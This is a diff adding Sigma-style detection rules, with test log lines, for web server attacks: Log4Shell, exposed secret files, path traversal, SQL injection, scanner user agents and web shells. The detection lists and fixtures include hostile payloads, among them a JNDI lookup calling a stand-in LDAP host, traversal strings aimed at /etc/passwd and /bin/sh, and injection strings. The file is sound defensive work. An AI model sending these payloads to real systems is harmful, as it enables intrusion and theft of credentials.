@@ -1,0 +1,268 @@
+# Web server access logs (nginx, Apache, Caddy in the common format).
+title: Log4Shell probe
+id: b0985003-f505-48f9-8266-152ad30dd8eb
+status: stable
+level: high
+description: >-
+  A request carries a Log4j lookup (CVE-2021-44228). A server running a Log4j
+  that still has the flaw would fetch and run code from the address in it.
+tags: [attack.initial-access, attack.t1190, cve.2021-44228]
+logsource:
+  category: webserver
+detection:
+  keywords:
+    - '${jndi:'
+    - '%24%7bjndi:'
+    - '$%7bjndi:'
+    - '${${'
+    - '${lower:'
+    - '${upper:'
+    - '${env:'
+    - '${::-'
+  condition: keywords
+wardeon:
+  group-by: [source.ip]
+  tests:
+    attack:
+      - source: file
+        message: '203.0.113.7 - - [29/Dec/2026:12:00:01 +0700] "GET / HTTP/1.1" 200 5 "-" "${jndi:ldap://203.0.113.9/a}"'
+      - source: file
+        message: '203.0.113.7 - - [29/Dec/2026:12:00:01 +0700] "GET /?x=${${lower:j}ndi:ldap://203.0.113.9/a} HTTP/1.1" 404 5 "-" "-"'
+    benign:
+      - source: file
+        message: '198.51.100.4 - - [29/Dec/2026:12:00:01 +0700] "GET /docs/jndi HTTP/1.1" 200 512 "-" "Mozilla/5.0"'
+---
+title: Secret file served
+id: f784799f-01f1-45b6-b85f-2642c8283d50
+status: stable
+level: critical
+description: >-
+  The web server answered 200 to a request for a file that holds secrets.
+  Take the file out of the web root and change every secret in it.
+tags: [attack.credential-access, attack.t1552.001, attack.t1190]
+falsepositives:
+  - An application that answers 200 to every path
+logsource:
+  category: webserver
+detection:
+  served:
+    sc-status: 200
+  file:
+    cs-uri-stem|endswith:
+      - '/.env'
+      - '/.git/config'
+      - '/.git/HEAD'
+      - '/.aws/credentials'
+      - '/.ssh/id_rsa'
+      - '/.ssh/id_ed25519'
+      - '/.htpasswd'
+      - '/wp-config.php.bak'
+      - '/wp-config.php~'
+      - '/.docker/config.json'
+      - '/.npmrc'
+      - '/dump.sql'
+      - '/backup.sql'
+  empty:
+    http.response.body.bytes: 0
+  condition: served and file and not empty
+wardeon:
+  group-by: [host.name, url.path]
+  tests:
+    attack:
+      - source: file
+        message: '203.0.113.7 - - [29/Dec/2026:12:00:01 +0700] "GET /.env HTTP/1.1" 200 812 "-" "curl/8"'
+    benign:
+      - source: file
+        message: '203.0.113.7 - - [29/Dec/2026:12:00:01 +0700] "GET /.env HTTP/1.1" 404 153 "-" "curl/8"'
+---
+title: Path traversal in a request
+id: ee1bbe62-e3fc-446f-9cbb-9510896d356f
+name: web_traversal
+status: stable
+level: medium
+description: A request climbs out of the web root, or names a system file, to read what it should not.
+tags: [attack.discovery, attack.t1083, attack.t1190]
+logsource:
+  category: webserver
+detection:
+  climb:
+    cs-uri|contains:
+      - '../..'
+      - '..%2f..'
+      - '%2e%2e/'
+      - '%2e%2e%2f'
+      - '..%5c'
+      - '..%252f'
+      - '..%c0%af'
+      - '..;/'
+  file:
+    cs-uri|contains:
+      - '/etc/passwd'
+      - '%2fetc%2fpasswd'
+      - '/etc/shadow'
+      - '/proc/self/environ'
+      - 'win.ini'
+  condition: 1 of them
+wardeon:
+  group-by: [source.ip]
+  tests:
+    attack:
+      - source: file
+        message: '203.0.113.7 - - [29/Dec/2026:12:00:01 +0700] "GET /cgi-bin/%2e%2e/%2e%2e/bin/sh HTTP/1.1" 400 5 "-" "-"'
+      - source: file
+        message: '203.0.113.7 - - [29/Dec/2026:12:00:01 +0700] "GET /view?f=/etc/passwd HTTP/1.1" 200 5 "-" "-"'
+    benign:
+      - source: file
+        message: '198.51.100.4 - - [29/Dec/2026:12:00:01 +0700] "GET /a/../b/style.css HTTP/1.1" 200 512 "-" "Mozilla/5.0"'
+---
+title: SQL injection in a request
+id: 74376732-975a-45c7-ac66-bfd923fbcbdc
+name: web_sqli
+status: stable
+level: medium
+description: A request carries SQL meant to run in the site's database.
+tags: [attack.initial-access, attack.t1190]
+logsource:
+  category: webserver
+detection:
+  selection:
+    cs-uri|re|i:
+      # A space, or one of the ways to write one that a database accepts.
+      - 'union(\s|\+|%(20|09|0a|0b|0c|0d|a0)|/\*.*?\*/)+(all(\s|\+|%(20|09|0a|0b|0c|0d|a0)|/\*.*?\*/)+|distinct(\s|\+|%(20|09|0a|0b|0c|0d|a0)|/\*.*?\*/)+)?select\b'
+      - '(''|%27)(\s|\+|%(20|09|0a|0b|0c|0d|a0)|/\*.*?\*/)*(or|and)(\s|\+|%(20|09|0a|0b|0c|0d|a0)|/\*.*?\*/)+(''|%27)?\d+(''|%27)?(\s|\+|%(20|09|0a|0b|0c|0d|a0)|/\*.*?\*/)*(=|%3d)'
+      - '(sleep|benchmark|pg_sleep)(\(|%28)'
+      - 'waitfor(\s|\+|%(20|09|0a|0b|0c|0d|a0)|/\*.*?\*/)+delay'
+      - 'information_schema'
+  condition: selection
+wardeon:
+  group-by: [source.ip]
+  tests:
+    attack:
+      - source: file
+        message: '203.0.113.7 - - [29/Dec/2026:12:00:01 +0700] "GET /p?id=1%20UNION%20ALL%20SELECT%201,2 HTTP/1.1" 200 5 "-" "-"'
+      - source: file
+        message: '203.0.113.7 - - [29/Dec/2026:12:00:01 +0700] "GET /p?id=1/**/union%0aselect(1) HTTP/1.1" 200 5 "-" "-"'
+      - source: file
+        message: "203.0.113.7 - - [29/Dec/2026:12:00:01 +0700] \"GET /p?id=1'+or+1=1-- HTTP/1.1\" 200 5 \"-\" \"-\""
+    benign:
+      - source: file
+        message: '198.51.100.4 - - [29/Dec/2026:12:00:01 +0700] "GET /search?q=student+union+selection HTTP/1.1" 200 512 "-" "Mozilla/5.0"'
+      - source: file
+        message: '198.51.100.4 - - [29/Dec/2026:12:00:01 +0700] "GET /products?colour=red&size=42 HTTP/1.1" 200 512 "-" "Mozilla/5.0"'
+---
+title: Attack tool at the web server
+id: 4dc925e2-6ec9-42c2-9d29-bdfedacb6def
+status: stable
+level: medium
+description: A request names an attack tool as its browser. Whoever runs one openly is rarely careful, and rarely alone.
+tags: [attack.reconnaissance, attack.t1595.002]
+falsepositives:
+  - Your own security tests
+logsource:
+  category: webserver
+detection:
+  selection:
+    cs-user-agent|contains:
+      - sqlmap
+      - nikto
+      - nuclei
+      - masscan
+      - zgrab
+      - gobuster
+      - dirbuster
+      - feroxbuster
+      - ffuf
+      - wpscan
+      - acunetix
+      - nessus
+      - 'Fuzz Faster'
+      - hydra
+  condition: selection
+wardeon:
+  group-by: [source.ip]
+  tests:
+    attack:
+      - source: file
+        message: '203.0.113.7 - - [29/Dec/2026:12:00:01 +0700] "GET / HTTP/1.1" 200 5 "-" "sqlmap/1.8.2#stable (https://sqlmap.org)"'
+    benign:
+      - source: file
+        message: '198.51.100.4 - - [29/Dec/2026:12:00:01 +0700] "GET / HTTP/1.1" 200 5 "-" "Mozilla/5.0 (X11; Linux x86_64)"'
+---
+title: Page not found
+id: 0f08c5d4-bb0c-40be-b6ac-c075d481bfa2
+name: web_not_found
+status: stable
+level: informational
+description: A request for something that is not there. Another rule counts them.
+logsource:
+  category: webserver
+detection:
+  selection:
+    sc-status: [404, 403]
+  condition: selection
+wardeon:
+  tests:
+    attack:
+      - source: file
+        message: '203.0.113.7 - - [29/Dec/2026:12:00:01 +0700] "GET /admin.php HTTP/1.1" 404 153 "-" "-"'
+    benign:
+      - source: file
+        message: '203.0.113.7 - - [29/Dec/2026:12:00:01 +0700] "GET /404 HTTP/1.1" 200 404 "-" "-"'
+---
+title: Web server searched for hidden pages
+id: ab0414dc-c6bf-4aee-af41-75fcb982ae05
+status: stable
+level: medium
+description: >-
+  One address asked for 40 different pages that are not there within a
+  minute: a program looking for forgotten files and admin pages.
+tags: [attack.reconnaissance, attack.t1595.003]
+falsepositives:
+  - A crawler following an old site map
+correlation:
+  type: value_count
+  rules: [web_not_found]
+  group-by: [source.ip]
+  timespan: 1m
+  condition:
+    field: url.path
+    gte: 40
+wardeon:
+  tests:
+    attack:
+      - source: file
+        message: '203.0.113.7 - - [29/Dec/2026:12:00:01 +0700] "GET /admin{n}.php HTTP/1.1" 404 153 "-" "-"'
+        repeat: 40
+        every: 1s
+    benign:
+      - source: file
+        message: '198.51.100.4 - - [29/Dec/2026:12:00:01 +0700] "GET /favicon.ico HTTP/1.1" 404 153 "-" "-"'
+        repeat: 60
+        every: 1s
+---
+title: Web shell called
+id: a48acc48-6184-45f8-9b23-c618f369c18b
+status: stable
+level: high
+description: >-
+  A script in an upload or image folder was called and answered. Uploaded
+  files should never run; a script there is usually an attacker's way back
+  in.
+tags: [attack.persistence, attack.t1505.003]
+logsource:
+  category: webserver
+detection:
+  place:
+    cs-uri-stem|re|i: '/(uploads?|files|images?|img|media|tmp|cache|avatars?)/([^?]*/)?[^/?]+\.(php\d?|phtml|phar|jspx?|aspx?|cgi)$'
+  answered:
+    sc-status: 200
+  condition: place and answered
+wardeon:
+  group-by: [host.name, url.path]
+  tests:
+    attack:
+      - source: file
+        message: '203.0.113.7 - - [29/Dec/2026:12:00:01 +0700] "POST /wp-content/uploads/2026/12/x.php HTTP/1.1" 200 88 "-" "-"'
+    benign:
+      - source: file
+        message: '198.51.100.4 - - [29/Dec/2026:12:00:01 +0700] "GET /uploads/photo.jpg?x=a.php HTTP/1.1" 200 88 "-" "-"'
